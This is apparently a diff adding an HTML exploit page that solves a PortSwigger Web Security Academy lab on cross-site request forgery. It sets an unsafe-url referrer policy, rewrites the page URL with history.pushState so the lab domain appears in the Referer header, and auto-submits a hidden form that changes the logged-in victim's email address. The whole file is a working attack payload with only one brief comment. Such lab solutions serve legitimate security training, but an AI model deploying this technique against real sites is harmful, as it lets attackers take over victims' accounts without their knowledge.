@@ -1,0 +1,17 @@
+<html>
+    <head>
+        <meta name="referrer" content="unsafe-url">
+    </head>
+    <body>
+        <script>history.pushState('','','/?0ab2008203d890798022031d00e40017.web-security-academy.net')
+            //changes the URL of the exploit page before submitting the form.
+        </script> 
+        <form action="https://0ab2008203d890798022031d00e40017.web-security-academy.net/my-account/change-email" method="post" id="csrf-form">
+            <input type="hidden" name="email" value="test1@test.ca">
+        </form>
+    
+        <script>
+            document.getElementById("csrf-form").submit();
+        </script>
+    </body>
+</html>
